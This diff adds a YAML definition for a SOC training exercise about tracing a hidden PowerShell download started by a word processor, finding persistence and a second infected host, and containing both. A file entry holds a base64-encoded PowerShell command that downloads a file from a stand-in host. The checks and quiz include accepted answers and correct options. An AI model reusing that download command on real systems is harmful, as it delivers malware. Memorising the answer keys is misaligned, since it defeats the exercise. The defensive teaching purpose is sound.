@@ -1,0 +1,53 @@
+schema_version: 1
+id: 10-suspicious-program
+title: "Who started whom?"
+summary: The word processor at the reception has started a hidden program. Read the family tree of the processes, find out what it does and where else it is, and clean two computers in the right order.
+track: core
+difficulty: intermediate
+estimated_minutes: 65
+tags: [edr, process tree, powershell, persistence, beacon, isolation, containment]
+objectives: [Read a process tree, Decode a hidden command without running it, "Find persistence, connections and other infected computers", "Isolate, save evidence and clean in the right order"]
+standards: {mitre_attack: [T1204.002, T1059.001, T1027, T1053.005, T1071.001, T1087.002], nist: [SP 800-61r3, SP 800-83r1], cis: ["Control 10", "Control 13.7"]}
+lesson: lesson.md
+desktop:
+  machine: linux
+  kits: [soc]
+  apps: [bulkhead, watchroom, terminal, guide]
+  open: [bulkhead]
+  banner: "The hidden part of the command is in ~/command.txt"
+  notify: {title: "Detection on ws-21", body: "Bulkhead has seen something strange at the reception, yesterday at 14:06. It was marked as \"high\", and nobody was at the desk.", icon: bulkhead}
+  files:
+    - {path: /home/learner/command.txt, age: 0, content: "aQB3AHIAIABoAHQAdABwADoALwAvAGMAZABuAC0AcwB5AG4AYwAuAGUAeABhAG0AcABsAGUALwB1AC4AdAB4AHQAIAAtAE8AdQB0AEYAaQBsAGUAIAAkAGUAbgB2ADoAVABFAE0AUABcAHQAaQBkAGUALQB1AHAAZABhAHQAZQAuAGUAeABlAA==\n"}
+  soc:
+    page: search
+    range: "-24h"
+    stories: [host, merge]
+    whois:
+      - {value: cdn-sync.example, text: "Registered four days ago. The name sounds like a service for software updates. No known company uses it."}
+      - {value: 203.0.113.88, text: "A rented server. Two names point to it: cdn-sync.example and crane-servlce.example."}
+    edr:
+      live: [7640, 6204]
+      detections:
+        - {id: D-1, host: ws-21, at: "2026-11-17 14:06", title: Office program starts PowerShell with a hidden command, sev: high, pid: 7488, text: "docwriter.exe started powershell.exe. The window was hidden, and the command was encoded."}
+        - {id: D-2, host: ws-21, at: "2026-11-17 14:07", title: Program without a signature looks around in the network, sev: medium, pid: 7640, text: "tide-update.exe started whoami, net and ipconfig within five seconds."}
+checks:
+  - {id: parent, title: "Open the detection of 14:06 in **Bulkhead**, \"Office program starts PowerShell\". Which program started `powershell.exe`?", type: answer_submitted, prompt: "....exe", accept: [docwriter.exe, docwriter], verify: "wsearch -e -24h 'host=ws-21 Image=*powershell.exe EventID=1 | table ParentImage' | tail -1 | grep -o '[a-z]*\\.exe'"}
+  - {id: doc, title: "One step further back: which document had Tyler opened?", type: answer_submitted, prompt: File name, accept: [Delivery_note_8841.docm, "C:\\Users\\tyler\\Downloads\\Delivery_note_8841.docm"], verify: "wsearch 'host=ws-21 EventID=1 docm Image=*docwriter.exe | table CommandLine' | grep -o 'Delivery[^\"]*' | head -1"}
+  - {id: decode, title: "The command is encoded so that nobody can read it. The encoded part is in `~/command.txt`. Decode it. From which **domain** does it fetch a file?", detail: "It is base64, and inside is text in UTF-16", type: answer_submitted, prompt: Domain, accept: [cdn-sync.example, "http://cdn-sync.example/u.txt", "http://cdn-sync.example"], verify: "base64 -d ~/command.txt | iconv -f UTF-16LE -t UTF-8 | grep -o 'http://[^/]*' | cut -d/ -f3"}
+  - {id: unsigned, title: "In the tree there is exactly one program that nobody has signed. What is its name?", type: answer_submitted, prompt: "....exe", accept: [tide-update.exe], verify: "wsearch 'host=ws-21 EventID=1 Signed=false | table Image' | tail -1 | grep -o '[a-z-]*\\.exe'"}
+  - {id: ask, title: "It has looked around on the computer and in the network. For the members of which **group** did it ask?", type: answer_submitted, prompt: Group, accept: [domain admins, "domain admins /domain"], verify: "wsearch 'host=ws-21 Image=*net.exe | table CommandLine' | tail -1 | cut -d'\"' -f2"}
+  - {id: stay, title: "It wants to be there after a restart, too. Under which name has it made a scheduled task?", type: answer_submitted, prompt: Name, accept: [tide update], verify: "wsearch 'host=ws-21 Image=*schtasks.exe | table CommandLine' | grep -o 'tn \"[^\"]*' | cut -d'\"' -f2 | head -1"}
+  - {id: beacon, title: "In **Watchroom**, look at the connections of ws-21 (10.20.4.121) to this domain. Every how many minutes does the program call home?", type: answer_submitted, prompt: Minutes, accept: ["5", five, "5 minutes"], verify: "wsearch -e '2026-11-17 16:00' -l '2026-11-17 17:00' 'sourcetype=proxy:web src=10.20.4.121 domain=cdn-sync.example | stats count | eval m=60/count | table m' | tail -1 | tr -d ' '"}
+  - {id: iso, title: "Cut `ws-21` off from the network. Tyler can drink a coffee", type: simulated_state, condition: "edr.ws-21.iso"}
+  - {id: save, title: "Before you end or delete anything on `ws-21`: save the evidence, also what is only in memory", type: simulated_state, condition: "edr.ws-21.took || edr.ws-21.late"}
+  - {id: hunt, title: "Search **all** computers for this file, by its hash. Where else has it run?", type: answer_submitted, prompt: Computer, accept: [ws-34], verify: "wsearch 'EventID=1 Signed=false NOT host=ws-21 | table host' | tail -1"}
+  - {id: way, title: "How did it get there? From which folder in the network was it started on that second computer?", type: answer_submitted, prompt: "\\\\server\\folder", accept: ["\\\\files01\\dispatch", "\\\\files01\\dispatch\\", "files01\\dispatch", "\\\\files01\\dispatch\\tide-update.exe", "dispatch", "//files01/dispatch"], verify: "wsearch 'host=ws-34 Signed=false | table Image' | tail -1 | sed 's/.tide-update.exe//'"}
+  - {id: clean, title: "Clean both computers: isolate the second one as well, lock the file away, and remove what would start it again", type: simulated_state, condition: "edr.ws-34.iso && edrclean(ws-21, ws-34)"}
+  - {id: door, title: "Nobody else shall reach this server. Block the domain or its address in **Watchroom**", detail: "Page Cases or Alerts, **Respond...**. If there is no case yet, make one", type: simulated_state, condition: "blocked.cdn-sync.example || blocked.203.0.113.88"}
+flags: []
+quiz:
+  - {id: q1, prompt: "Why is \"docwriter.exe started powershell.exe\" more interesting than \"powershell.exe was started\"?", options: ["DocWriter is not allowed in companies", "PowerShell is always malware", "PowerShell is normal for an administrator, but a word processor has no reason to start it", "Because docwriter comes first in the alphabet"], correct: 2, explanation: "The program alone says little. The parent tells the story. This is why the process tree is the heart of every EDR."}
+  - {id: q2, prompt: "Why do you isolate the computer before you end the program?", options: ["It looks more professional", "It stops the harm and destroys nothing", "Isolated computers are faster and easier to clean", "Otherwise the hash changes"], correct: 1, explanation: "Isolation stops the harm, and destroys nothing. If you end the program first, its memory is gone, and an attacker who is watching knows that he was seen."}
+  - {id: q3, prompt: "You end the program, and two minutes later it runs again. Why?", options: ["The EDR is broken", "The user has started it", "Windows starts every program twice for safety", "There is still an autostart"], correct: 3, explanation: "Whoever wants to stay prepares a way back. So first look for the persistence, then remove program, file and task together."}
+  - {id: q4, prompt: "What does a missing signature tell you?", options: ["Nobody known vouches for it", "The program is malware for sure, and must be deleted", "The program is very old", "The user has no rights"], correct: 0, explanation: "Many harmless small tools are not signed, and some malware is. It is one sign among others: the folder, the parent, the name, the connections."}
+  - {id: q5, prompt: "Why do you search for the hash and not for the file name?", options: ["Hashes are shorter", "File names are secret", "The hash finds the same file under any name", "The hash shows who wrote the file and when it was"], correct: 2, explanation: "A copy with another name has the same hash. The other way round, a tiny change makes a new hash, so also search for the domain and the behaviour."}
